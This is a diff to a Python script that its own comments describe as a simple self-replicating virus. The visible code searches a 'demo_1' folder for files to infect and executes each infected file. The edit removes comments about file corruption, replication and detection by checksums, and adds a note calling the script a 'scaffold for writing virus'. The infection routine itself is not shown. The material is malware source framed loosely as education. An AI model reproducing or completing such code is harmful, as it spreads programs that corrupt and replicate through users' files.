@@ -1,17 +1,9 @@
 #!/usr/bin/env python3
 import os, sys, subprocess, time
-#simple replicating virus 1 
-# it will corrupt files. Add an extra line. 
-# suspicious: replicating itself, overwriting key OS systems files 
-# detect through checksums, heuristics (virus-like behaviour)
+
 # reference: https://www.geeksforgeeks.org/python/viruses-from-newbie-to-pro/ 
 # reference: https://dev.to/kaishira/computer-viruses-in-practice-self-replication-e10 -> idea for changing file extension & contents
-
-# if spread-condition true begin loop 
-# for each target file 
-# if they are affected then 
-#   copy instructions
-
+# usage: scaffold for writing virus
 
 # insertion phase: search for files to infect in a specific folder. Limit to files. 
 # for educational purposes. place in folder marked for DEMO_1, corrupt & replicate. 
@@ -60,7 +52,6 @@ def resolve_path():
     return new_path
 
 path = resolve_path()
-# this will only work on unix
 path = os.path.join(path, 'demo_1')
 findFiles(path)
 # execution phase: do something
@@ -68,4 +59,3 @@ for f in infectedFiles:
     subprocess.Popen(['python3', f])
     time.sleep(5)
 
-# self-replicating aspect
